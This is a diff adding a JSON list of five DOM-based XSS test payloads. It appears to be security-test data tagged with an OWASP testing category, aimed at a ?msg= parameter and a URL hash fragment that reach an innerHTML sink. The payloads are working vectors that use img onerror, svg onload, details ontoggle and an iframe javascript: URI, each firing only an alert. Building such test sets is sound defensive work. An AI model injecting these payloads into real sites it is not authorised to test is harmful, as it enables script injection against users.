@@ -1,0 +1,37 @@
+[
+  {
+    "id": "XSS-DOM-01",
+    "category": "DOM-based XSS (WSTG-CLNT-01)",
+    "target": "/?msg=",
+    "payload": "<img src=x onerror=alert('XSS-DOM-01')>",
+    "description": "Query parameter ?msg= written to #dom-welcome via innerHTML"
+  },
+  {
+    "id": "XSS-DOM-02",
+    "category": "DOM-based XSS (WSTG-CLNT-01)",
+    "target": "/?msg=",
+    "payload": "<svg onload=alert('XSS-DOM-02')>",
+    "description": "SVG onload via ?msg= innerHTML sink"
+  },
+  {
+    "id": "XSS-DOM-03",
+    "category": "DOM-based XSS (WSTG-CLNT-01)",
+    "target": "/#<payload>",
+    "payload": "<img src=x onerror=alert('XSS-DOM-03')>",
+    "description": "URL hash fragment written to #dom-welcome via innerHTML"
+  },
+  {
+    "id": "XSS-DOM-04",
+    "category": "DOM-based XSS (WSTG-CLNT-01)",
+    "target": "/?msg=",
+    "payload": "<details open ontoggle=alert('XSS-DOM-04')>",
+    "description": "HTML5 details ontoggle via ?msg= innerHTML sink"
+  },
+  {
+    "id": "XSS-DOM-05",
+    "category": "DOM-based XSS (WSTG-CLNT-01)",
+    "target": "/?msg=",
+    "payload": "<iframe src=\"javascript:alert('XSS-DOM-05')\"></iframe>",
+    "description": "Iframe javascript: URI via ?msg= innerHTML sink"
+  }
+]
